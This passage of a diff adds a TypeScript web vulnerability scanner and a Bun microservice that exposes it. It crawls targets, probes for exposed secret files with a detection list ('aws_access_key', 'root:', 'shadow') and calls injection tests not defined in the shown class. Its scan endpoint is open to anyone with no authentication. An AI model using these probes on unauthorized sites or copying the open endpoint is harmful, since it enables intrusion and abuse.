+   566→];
+   567→
+   568→// ============================================================================
+   569→// PROFESSIONAL WEB SCANNER CLASS
+   570→// ============================================================================
+   571→
+   572→export class ProfessionalWebScanner extends EventEmitter {
+   573→  private config: Required<WebScanConfig>;
+   574→  private client: HttpClient;
+   575→  private cancelled = false;
+   576→  private findings: VulnerabilityFinding[] = [];
+   577→  private crawledPages: CrawledPage[] = [];
+   578→  private discoveredTechnologies: Set<string> = new Set();
+   579→
+   580→  constructor(config: WebScanConfig) {
+   581→    super();
+   582→
+   583→    this.config = {
+   584→      targetUrl: config.targetUrl,
+   585→      maxDepth: config.maxDepth ?? 3,
+   586→      maxUrls: config.maxUrls ?? 50,
+   587→      enableSqli: config.enableSqli ?? true,
+   588→      enableXss: config.enableXss ?? true,
+   589→      enableSsrf: config.enableSsrf ?? true,
+   590→      enablePathTraversal: config.enablePathTraversal ?? true,
+   591→      enableCommandInjection: config.enableCommandInjection ?? true,
+   592→      enableXxe: config.enableXxe ?? true,
+   593→      enableSsti: config.enableSsti ?? true,
+   594→      enableHeaderAnalysis: config.enableHeaderAnalysis ?? true,
+   595→      enableInfoDisclosure: config.enableInfoDisclosure ?? true,
+   596→      rateLimitMs: config.rateLimitMs ?? 100,
+   597→      timeout: config.timeout ?? 10000,
+   598→      userAgent: config.userAgent ?? 'SecAuditBot/2.0',
+   599→      followRedirects: config.followRedirects ?? false,
+   600→      cookies: config.cookies ?? '',
+   601→      headers: config.headers ?? {},
+   602→    };
+   603→
+   604→    this.client = new HttpClient(this.config);
+   605→  }
+   606→
+   607→  /**
+   608→   * Execute full web security scan
+   609→   */
+   610→  async scan(): Promise<VulnerabilityFinding[]> {
+   611→    const startTime = new Date();
+   612→    this.findings = [];
+   613→    this.crawledPages = [];
+   614→    this.discoveredTechnologies.clear();
+   615→    this.cancelled = false;
+   616→
+   617→    try {
+   618→      this.emit('progress', this.createProgress('Initializing', 0, 'Starting scan...'));
+   619→
+   620→      // Phase 1: Initial Request & Header Analysis
+   621→      this.emit('progress', this.createProgress('Initial Analysis', 5, 'Fetching target...'));
+   622→      const initialResponse = await this.client.get(this.config.targetUrl);
+   623→      const crawledPage = this.parsePage(initialResponse, this.config.targetUrl);
+   624→      this.crawledPages.push(crawledPage);
+   625→
+   626→      // Phase 2: Technology Fingerprinting
+   627→      this.emit('progress', this.createProgress('Fingerprinting', 15, 'Detecting technologies...'));
+   628→      await this.detectTechnologies(initialResponse, crawledPage);
+   629→
+   630→      // Phase 3: Security Headers Analysis
+   631→      if (this.config.enableHeaderAnalysis) {
+   632→        this.emit('progress', this.createProgress('Header Analysis', 20, 'Analyzing security headers...'));
+   633→        await this.analyzeSecurityHeaders(initialResponse);
+   634→      }
+   635→
+   636→      // Phase 4: Information Disclosure Check
+   637→      if (this.config.enableInfoDisclosure) {
+   638→        this.emit('progress', this.createProgress('Information Disclosure', 30, 'Checking for sensitive files...'));
+   639→        await this.checkInformationDisclosure();
+   640→      }
+   641→
+   642→      // Phase 5: Crawl & Scan Forms
+   643→      this.emit('progress', this.createProgress('Vulnerability Scanning', 40, 'Scanning forms and parameters...'));
+   644→      
+   645→      if (crawledPage.forms.length > 0) {
+   646→        for (let i = 0; i < crawledPage.forms.length; i++) {
+   647→          if (this.cancelled) break;
+   648→          
+   649→          const form = crawledPage.forms[i];
+   650→          const formUrl = new URL(form.action || this.config.targetUrl, this.config.targetUrl).href;
+   651→          
+   652→          this.emit('progress', this.createProgress(
+   653→            'Vulnerability Scanning',
+   654→            40 + ((i / crawledPage.forms.length) * 40),
+   655→            `Scanning form ${i + 1}/${crawledPage.forms.length}`
+   656→          ));
+   657→
+   658→          // Test each input field
+   659→          for (const input of form.inputs) {
+   660→            if (this.cancelled) break;
+   661→            
+   662→            if (this.config.enableSqli) {
+   663→              await this.testSqlInjection(formUrl, form.method, input.name);
+   664→            }
+   665→            if (this.config.enableXss) {
+   666→              await this.testXss(formUrl, form.method, input.name);
+   667→            }
+   668→            if (this.config.enablePathTraversal) {
+   669→              await this.testPathTraversal(formUrl, form.method, input.name);
+   670→            }
+   671→            if (this.config.enableCommandInjection) {
+   672→              await this.testCommandInjection(formUrl, form.method, input.name);
+   673→            }
+   674→            if (this.config.enableSsti) {
+   675→              await this.testSsti(formUrl, form.method, input.name);
+   676→            }
+   677→            
+   678→            // Rate limiting
+   679→            if (this.config.rateLimitMs > 0) {
+   680→              await this.sleep(this.config.rateLimitMs);
+   681→            }
+   682→          }
+   683→        }
+   684→      }
+   685→
+   686→      // Phase 6: URL Parameter Scanning
+   687→      const urlParams = this.extractUrlParams(this.config.targetUrl);
+   688→      if (urlParams.length > 0) {
+   689→        for (const param of urlParams) {
+   690→          if (this.cancelled) break;
+   691→          
+   692→          if (this.config.enableSqli) {
+   693→            await this.testSqlInjection(this.config.targetUrl, 'GET', param);
+   694→          }
+   695→          if (this.config.enableXss) {
+   696→            await this.testXss(this.config.targetUrl, 'GET', param);
+   697→          }
+   698→          if (this.config.enableSsrf) {
+   699→            await this.testSsrf(this.config.targetUrl, 'GET', param);
+   700→          }
+   701→        }
+   702→      }
+   703→
+   704→      // Phase 7: Generate Summary
+   705→      this.emit('progress', this.createProgress('Complete', 100, 'Scan complete!'));
+   706→
+   707→      const endTime = new Date();
+   708→      this.emit('complete', {
+   709→        targetUrl: this.config.targetUrl,
+   710→        startTime,
+   711→        endTime,
+   712→        duration: endTime.getTime() - startTime.getTime(),
+   713→        pagesScanned: this.crawledPages.length,
+   714→        findings: this.findings,
+   715→        technologies: [...this.discoveredTechnologies],
+   716→        summary: this.generateSummary(),
+   717→      });
+   718→
+   719→      return this.findings;
+   720→
+   721→    } catch (error: any) {
+   722→      this.emit('error', { error: error.message, stack: error.stack });
+   723→      throw error;
+   724→    }
+   725→  }
+   726→
+   727→  /**
+   728→   * Crawl website and discover pages
+   729→   */
+   730→  async crawl(): Promise<CrawledPage[]> {
+   731→    const visited = new Set<string>();
+   732→    const queue: string[] = [this.config.targetUrl];
+   733→    const pages: CrawledPage[] = [];
+   734→
+   735→    while (queue.length > 0 && pages.length < this.config.maxUrls) {
+   736→      if (this.cancelled) break;
+   737→
+   738→      const url = queue.shift()!;
+   739→      if (visited.has(url)) continue;
+   740→      visited.add(url);
+   741→
+   742→      try {
+   743→        const response = await this.client.get(url);
+   744→        const page = this.parsePage(response, url);
+   745→        page.links.forEach(link => {
+   746→          if (!visited.has(link) && this.isSameOrigin(link, this.config.targetUrl)) {
+   747→            queue.push(link);
+   748→          }
+   749→        });
+   750→
+   751→        pages.push(page);
+   752→        this.emit('crawled', page);
+   753→      } catch (error) {
+   754→        // Skip failed URLs
+   755→      }
+   756→
+   757→      if (this.config.rateLimitMs > 0) {
+   758→        await this.sleep(this.config.rateLimitMs);
+   759→      }
+   760→    }
+   761→
+   762→    return pages;
+   763→  }
+   764→
+   765→  /**
+   766→   * Cancel running scan
+   767→   */
+   768→  cancel(): void {
+   769→    this.cancelled = true;
+   770→    this.emit('cancelled');
+   771→  }
+   772→
+   773→  /**
+   774→   * Get current scan status
+   775→   */
+   776→  getStatus(): { isRunning: boolean; findingsCount: number; pagesScanned: number } {
+   777→    return {
+   778→      isRunning: !this.cancelled,
+   779→      findingsCount: this.findings.length,
+   780→      pagesScanned: this.crawledPages.length,
+   781→    };
+   782→  }
+   783→
+   784→  // ==========================================================================
+   785→  // PRIVATE METHODS - PARSING
+   786→  // ==========================================================================
+   787→
+   788→  private parsePage(response: HttpResponse, url: string): CrawledPage {
+   789→    const forms = this.extractForms(response.body, url);
+   790→    const links = this.extractLinks(response.body, url);
+   791→    const comments = this.extractComments(response.body);
+   792→    
+   793→    return {
+   794→      url,
+   795→      statusCode: response.status,
+   796→      contentType: response.headers['content-type'] || 'unknown',
+   797→      headers: response.headers,
+   798→      forms,
+   799→      links,
+   800→      comments,
+   801→      technologies: [],
+   802→      timestamp: new Date(),
+   803→    };
+   804→  }
+   805→
+   806→  private extractForms(html: string, baseUrl: string): FormDefinition[] {
+   807→    const forms: FormDefinition[] = [];
+   808→    const formRegex = /<form[^>]*>([\s\S]*?)<\/form>/gi;
+   809→    let match;
+   810→
+   811→    while ((match = formRegex.exec(html)) !== null) {
+   812→      const formHtml = match[1];
+   813→      const attrs = this.parseAttributes(match[0]);
+   814→      const inputs = this.extractInputs(formHtml);
+   815→
+   816→      forms.push({
+   817→        action: attrs.action ? new URL(attrs.action, baseUrl).href : baseUrl,
+   818→        method: (attrs.method || 'GET').toUpperCase(),
+   819→        inputs,
+   820→        enctype: attrs.enctype,
+   821→      });
+   822→    }
+   823→
+   824→    return forms;
+   825→  }
+   826→
+   827→  private extractInputs(html: string): FormInput[] {
+   828→    const inputs: FormInput[] = [];
+   829→    const inputRegex = /<(input|textarea|select)[^>]*>/gi;
+   830→    let match;
+   831→
+   832→    while ((match = inputRegex.exec(html)) !== null) {
+   833→      const attrs = this.parseAttributes(match[0]);
+   834→      inputs.push({
+   835→        name: attrs.name || attrs.id || '',
+   836→        type: attrs.type || (match[1].toLowerCase() === 'textarea' ? 'textarea' : 'text'),
+   837→        value: attrs.value,
+   838→      });
+   839→    }
+   840→
+   841→    return inputs;
+   842→  }
+   843→
+   844→  private extractLinks(html: string, baseUrl: string): string[] {
+   845→    const links: string[] = [];
+   846→    const linkRegex = /href=["']([^"']+)["']/gi;
+   847→    let match;
+   848→
+   849→    while ((match = linkRegex.exec(html)) !== null) {
+   850→      try {
+   851→        const href = match[1];
+   852→        if (!href.startsWith('#') && !href.startsWith('javascript:') && !href.startsWith('mailto:')) {
+   853→          const absoluteUrl = new URL(href, baseUrl).href;
+   854→          if (absoluteUrl.startsWith(baseUrl.substring(0, baseUrl.indexOf('/', 8)))) {
+   855→            links.push(absoluteUrl);
+   856→          }
+   857→        }
+   858→      } catch (e) {
+   859→        // Invalid URL
+   860→      }
+   861→    }
+   862→
+   863→    return [...new Set(links)];
+   864→  }
+   865→
+   866→  private extractComments(html: string): string[] {
+   867→    const comments: string[] = [];
+   868→    const commentRegex = /<!--([\s\S]*?)-->/g;
+   869→    let match;
+   870→
+   871→    while ((match = commentRegex.exec(html)) !== null) {
+   872→      comments.push(match[1].trim());
+   873→    }
+   874→
+   875→    return comments;
+   876→  }
+   877→
+   878→  private parseAttributes(tag: string): Record<string, string> {
+   879→    const attrs: Record<string, string> = {};
+   880→    const attrRegex = /(\w+)=["']([^"']*)["']/g;
+   881→    let match;
+   882→
+   883→    while ((match = attrRegex.exec(tag)) !== null) {
+   884→      attrs[match[1]] = match[2];
+   885→    }
+   886→
+   887→    return attrs;
+   888→  }
+   889→
+   890→  private extractUrlParams(url: string): string[] {
+   891→    try {
+   892→      const parsedUrl = new URL(url);
+   893→      return [...parsedUrl.searchParams.keys()];
+   894→    } catch {
+   895→      return [];
+   896→    }
+   897→  }
+   898→
+   899→  private isSameOrigin(url1: string, url2: string): boolean {
+   900→    try {
+   901→      const u1 = new URL(url1);
+   902→      const u2 = new URL(url2);
+   903→      return u1.origin === u2.origin;
+   904→    } catch {
+   905→      return false;
+   906→    }
+   907→  }
+   908→
+   909→  // ==========================================================================
+   910→  // PRIVATE METHODS - DETECTION ENGINES
+   911→  // ==========================================================================
+   912→
+   913→  private async detectTechnologies(response: HttpResponse, page: CrawledPage): Promise<void> {
+   914→    const content = response.body.toLowerCase();
+   915→    const headers = JSON.stringify(response.headers).toLowerCase();
+   916→
+   917→    for (const tech of TECHNOLOGY_FINGERPRINTS) {
+   918→      if (tech.pattern.test(content) || tech.pattern.test(headers)) {
+   919→        this.discoveredTechnologies.add(tech.name);
+   920→      }
+   921→    }
+   922→
+   923→    // Server header detection
+   924→    const serverHeader = response.headers['server'];
+   925→    if (serverHeader) {
+   926→      this.discoveredTechnologies.add(`Server: ${serverHeader}`);
+   927→    }
+   928→
+   929→    // X-Powered-By detection
+   930→    const poweredBy = response.headers['x-powered-by'];
+   931→    if (poweredBy) {
+   932→      this.discoveredTechnologies.add(poweredBy);
+   933→    }
+   934→
+   935→    // Emit detected technologies
+   936→    if (this.discoveredTechnologies.size > 0) {
+   937→      this.emit('technologies', [...this.discoveredTechnologies]);
+   938→    }
+   939→  }
+   940→
+   941→  private async analyzeSecurityHeaders(response: HttpResponse): Promise<void> {
+   942→    const missingHeaders: typeof SECURITY_HEADERS = [];
+   943→
+   944→    for (const secHeader of SECURITY_HEADERS) {
+   945→      const headerValue = response.headers[secHeader.header.toLowerCase()];
+   946→      
+   947→      if (!headerValue) {
+   948→        missingHeaders.push(secHeader);
+   949→        
+   950→        this.findings.push({
+   951→          id: this.generateId(),
+   952→          type: 'MISSING_SECURITY_HEADER',
+   953→          severity: secHeader.severity,
+   954→          confidence: 1.0,
+   955→          title: `Missing ${secHeader.shortName} Header`,
+   956→          description: `${secHeader.description}. This header is not present in responses.`,
+   957→          location: {
+   958→            url: this.config.targetUrl,
+   959→            method: 'GET',
+   960→            header: secHeader.header,
+   961→          },
+   962→          evidence: {
+   963→            request: `GET ${this.config.targetUrl}`,
+   964→            response: `Header ${secHeader.header} is missing`,
+   965→            payload: '',
+   966→          },
+   967→          remediation: `Add the following header to all responses:\n${secHeader.header}: <appropriate-value>\n\nSee https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/${secHeader.header} for configuration options.`,
+   968→          references: [
+   969→            `https://owasp.org/www-project-secure-headers/`,
+   970→            `https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/${secHeader.header}`,
+   971→          ],
+   972→          cwe: 'CWE-693',
+   973→          cvssScore: 4.0,
+   974→          owaspCategory: 'A05:2021-Security Misconfiguration',
+   975→        });
+   976→      }
+   977→    }
+   978→
+   979→    // Check for information leakage in headers
+   980→    const serverHeader = response.headers['server'];
+   981→    if (serverHeader && serverHeader.match(/\d+\.\d+/)) {
+   982→      this.findings.push({
+   983→        id: this.generateId(),
+   984→        type: 'SERVER_INFO_LEAKAGE',
+   985→        severity: 'LOW',
+   986→        confidence: 0.95,
+   987→        title: 'Server Version Information Disclosure',
+   988→        description: `The server is disclosing its version: ${serverHeader}. This information can help attackers identify known vulnerabilities.`,
+   989→        location: { url: this.config.targetUrl, method: 'GET' },
+   990→        evidence: {
+   991→          request: `GET ${this.config.targetUrl}`,
+   992→          response: `Server: ${serverHeader}`,
+   993→          payload: '',
+   994→        },
+   995→        remediation: 'Configure the server to hide or minimize version information in the Server header.',
+   996→        references: ['CWE-200'],
+   997→        cvssScore: 2.4,
+   998→        owaspCategory: 'A09:2021-Security Logging and Monitoring Failures',
+   999→      });
+  1000→    }
+  1001→
+  1002→    // Check for debug headers
+  1003→    const debugHeaders = ['X-Debug-Token', 'X-Runtime', 'X-Request-Id'];
+  1004→    for (const debugHeader of debugHeaders) {
+  1005→      if (response.headers[debugHeader.toLowerCase()]) {
+  1006→        this.findings.push({
+  1007→          id: this.generateId(),
+  1008→          type: 'INFORMATION_DISCLOSURE',
+  1009→          severity: 'LOW',
+  1010→          confidence: 0.8,
+  1011→          title: 'Debug Header Present',
+  1012→          description: `Debug header ${debugHeader} is present which may leak implementation details.`,
+  1013→          location: { url: this.config.targetUrl, method: 'GET' },
+  1014→          evidence: {
+  1015→            request: `GET ${this.config.targetUrl}`,
+  1016→            response: `${debugHeader}: ${response.headers[debugHeader.toLowerCase()]}`,
+  1017→            payload: '',
+  1018→          },
+  1019→          remediation: `Remove ${debugHeader} header from production responses.`,
+  1020→          references: ['CWE-209'],
+  1021→          cvssScore: 2.0,
+  1022→        });
+  1023→      }
+  1024→    }
+  1025→  }
+  1026→
+  1027→  private async checkInformationDisclosure(): Promise<void> {
+  1028→    const baseUrl = new URL(this.config.targetUrl);
+  1029→
+  1030→    for (const disc of DISCLOSURE_PATHS) {
+  1031→      if (this.cancelled) break;
+  1032→
+  1033→      try {
+  1034→        const checkUrl = `${baseUrl.origin}${disc.path}`;
+  1035→        const response = await this.client.get(checkUrl);
+  1036→
+  1037→        // Check if file exists (not 404 or redirect)
+  1038→        if (response.status >= 200 && response.status < 400 && response.status !== 304) {
+  1039→          // Verify it's actually sensitive content (not just a normal page)
+  1040→          const isSensitive = this.isSensitiveContent(response.body, disc.path);
+  1041→          
+  1042→          if (isSensitive || response.status === 200) {
+  1043→            this.findings.push({
+  1044→              id: this.generateId(),
+  1045→              type: disc.path.includes('.env') || disc.path.includes('.key') || disc.path.includes('password')
+  1046→                ? 'SENSITIVE_DATA_EXPOSURE'
+  1047→                : disc.path.includes('.git') || disc.path.includes('.svn')
+  1048→                ? 'GIT_DISCLOSURE'
+  1049→                : 'INFORMATION_DISCLOSURE',
+  1050→              severity: disc.severity as any,
+  1051→              confidence: isSensitive ? 0.95 : 0.7,
+  1052→              title: `Sensitive File Exposure: ${disc.name}`,
+  1053→              description: `Sensitive file or directory "${disc.path}" is accessible publicly.`,
+  1054→              location: { url: checkUrl, method: 'GET' },
+  1055→              evidence: {
+  1056→                request: `GET ${checkUrl}`,
+  1057→                response: response.body.substring(0, 500),
+  1058→                payload: '',
+  1059→              },
+  1060→              remediation: `Remove or restrict access to ${disc.path}. Configure proper authorization and authentication.`,
+  1061→              references: ['CWE-538', 'OWASP-A01:2021-Broken Access Control'],
+  1062→              cvssScore: disc.severity === 'CRITICAL' ? 9.8 : disc.severity === 'HIGH' ? 7.5 : 5.0,
+  1063→              owaspCategory: 'A01:2021-Broken Access Control',
+  1064→            });
+  1065→          }
+  1066→        }
+  1067→      } catch (error) {
+  1068→        // Skip failed requests
+  1069→      }
+  1070→
+  1071→      if (this.config.rateLimitMs > 0) {
+  1072→        await this.sleep(Math.min(this.config.rateLimitMs, 50)); // Faster for disclosure checks
+  1073→      }
+  1074→    }
+  1075→  }
+  1076→
+  1077→  private isSensitiveContent(body: string, path: string): boolean {
+  1078→    // Check for common sensitive content patterns using string matching
+  1079→    const lowerBody = body.toLowerCase();
+  1080→    const sensitiveStrings = [
+  1081→      'password', 'passwd', 'api_key', 'apikey', 'secret',
+  1082→      'private_key', 'privatekey', 'begin private key', 'begin certificate',
+  1083→      '[client]', 'svn format', 'db_', 'aws_access_key',
+  1084→      'akia', 'mysql', 'postgres', 'mongodb', 'wp_set_password',
+  1085→      'root:', 'bin:', 'daemon:', 'shadow'
+  1086→    ];
+  1087→
+  1088→    for (const str of sensitiveStrings) {
+  1089→      if (lowerBody.includes(str)) {
+  1090→        return true;
+  1091→      }
+  1092→    }
+  1093→
+  1094→    // Specific file checks
+  1095→    if (path.endsWith('.env')) {
+  1096→      return /^[A-Z_]+=/m.test(body);
+  1097→    }
+  1098→    if (path.includes('passwd') || path.includes('shadow')) {
+  1099→      return lowerBody.includes('root:') || lowerBody.includes('bin:');
+  1100→    }
+  1101→
+  1102→    return false;
+  1103→  }
+  1104→
+  1105→  // ==========================================================================
+  1106→  // UTILITY METHODS
+  1107→  // ==========================================================================
+  1108→
+  1109→  private injectPayloadToUrl(url: string, parameter: string, payload: string): string {
+  1110→    try {
+  1111→      const parsedUrl = new URL(url);
+  1112→      
+  1113→      if (parsedUrl.searchParams.has(parameter)) {
+  1114→        parsedUrl.searchParams.set(parameter, payload);
+  1115→      } else {
+  1116→        parsedUrl.searchParams.append(parameter, payload);
+  1117→      }
+  1118→      
+  1119→      return parsedUrl.toString();
+  1120→    } catch {
+  1121→      return `${url}?${parameter}=${payload}`;
+  1122→    }
+  1123→  }
+  1124→
+  1125→  private generateId(): string {
+  1126→    return `finding_${Date.now()}_${Math.random().toString(36).substring(2, 10)}`;
+  1127→  }
+  1128→
+  1129→  private createProgress(phase: string, progress: number, message: string): ScanProgress {
+  1130→    return {
+  1131→      phase,
+  1132→      progress,
+  1133→      currentUrl: this.config.targetUrl,
+  1134→      findingsCount: this.findings.length,
+  1135→      urlsScanned: this.crawledPages.length,
+  1136→      totalUrls: this.config.maxUrls,
+  1137→      message,
+  1138→    };
+  1139→  }
+  1140→
+  1141→  private generateSummary(): { critical: number; high: number; medium: number; low: number; info: number } {
+  1142→    return {
+  1143→      critical: this.findings.filter(f => f.severity === 'CRITICAL').length,
+  1144→      high: this.findings.filter(f => f.severity === 'HIGH').length,
+  1145→      medium: this.findings.filter(f => f.severity === 'MEDIUM').length,
+  1146→      low: this.findings.filter(f => f.severity === 'LOW').length,
+  1147→      info: this.findings.filter(f => f.severity === 'INFO').length,
+  1148→    };
+  1149→  }
+  1150→
+  1151→  private sleep(ms: number): Promise<void> {
+  1152→    return new Promise(resolve => setTimeout(resolve, ms));
+  1153→  }
+  1154→}
+  1155→
+  1156→// ============================================================================
+  1157→// EXPORTS
+  1158→// ============================================================================
+  1159→
+  1160→export default ProfessionalWebScanner;
+  1161→export { HttpClient };
+  1162→
+  1163→// ============================================================================
+  1164→// HTTP SERVER - Microservice Endpoint
+  1165→// ============================================================================
+  1166→
+  1167→const SERVER_PORT = parseInt(process.env.PORT || '3010', 10);
+  1168→
+  1169→const server = Bun.serve({
+  1170→  port: SERVER_PORT,
+  1171→  async fetch(req: Request): Promise<Response> {
+  1172→    const url = new URL(req.url);
+  1173→    
+  1174→    // CORS headers
+  1175→    const corsHeaders = {
+  1176→      'Access-Control-Allow-Origin': '*',
+  1177→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1178→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1179→    };
+  1180→    
+  1181→    if (req.method === 'OPTIONS') {
+  1182→      return new Response(null, { status: 204, headers: corsHeaders });
+  1183→    }
+  1184→    
+  1185→    // Health check
+  1186→    if (url.pathname === '/health' && req.method === 'GET') {
+  1187→      return Response.json({
+  1188→        status: 'ok',
+  1189→        service: 'web-scanner',
+  1190→        version: '1.0.0',
+  1191→        timestamp: new Date().toISOString(),
+  1192→        endpoints: ['/health', '/api/execute'],
+  1193→      }, { headers: corsHeaders });
+  1194→    }
+  1195→    
+  1196→    // Execute endpoint
+  1197→    if (url.pathname === '/api/execute' && req.method === 'POST') {
+  1198→      try {
+  1199→        const body = await req.json();
+  1200→        const { 
+  1201→          targetUrl, 
+  1202→          maxDepth, 
+  1203→          maxUrls,
+  1204→          enableSqli,
+  1205→          enableXss,
+  1206→          enableSsrf,
+  1207→          timeout,
+  1208→          userAgent,
+  1209→          cookies
+  1210→        } = body;
+  1211→        
+  1212→        if (!targetUrl) {
+  1213→          return Response.json({ 
+  1214→            success: false, 
+  1215→            error: 'Missing required parameter: targetUrl' 
+  1216→          }, { status: 400, headers: corsHeaders });
+  1217→        }
+  1218→        
+  1219→        const scanner = new ProfessionalWebScanner({
+  1220→          targetUrl,
+  1221→          maxDepth,
+  1222→          maxUrls,
+  1223→          enableSqli,
+  1224→          enableXss,
+  1225→          enableSsrf,
+  1226→          timeout,
+  1227→          userAgent,
+  1228→          cookies,
+  1229→        });
+  1230→        
+  1231→        // Set a timeout for the scan (5 minutes max)
+  1232→        const scanPromise = scanner.scan();
+  1233→        const timeoutPromise = new Promise((_, reject) => 
+  1234→          setTimeout(() => reject(new Error('Scan timeout exceeded (5 minutes)')), 300000)
+  1235→        );
+  1236→        
+  1237→        const result = await Promise.race([scanPromise, timeoutPromise]);
+  1238→        
+  1239→        return Response.json({
+  1240→          success: true,
+  1241→          data: result,
+  1242→        }, { headers: corsHeaders });
+  1243→      } catch (error) {
+  1244→        return Response.json({ 
+  1245→          success: false, 
+  1246→          error: error instanceof Error ? error.message : String(error) 
+  1247→        }, { status: 500, headers: corsHeaders });
+  1248→      }
+  1249→    }
+  1250→    
+  1251→    return Response.json({ error: 'Not Found' }, { status: 404, headers: corsHeaders });
+  1252→  },
+  1253→});
+  1254→
+  1255→console.log(`[web-scanner] Service running on port ${SERVER_PORT}`);
+  1256→export { server };
+  1257→
+  1258→
+  1259→
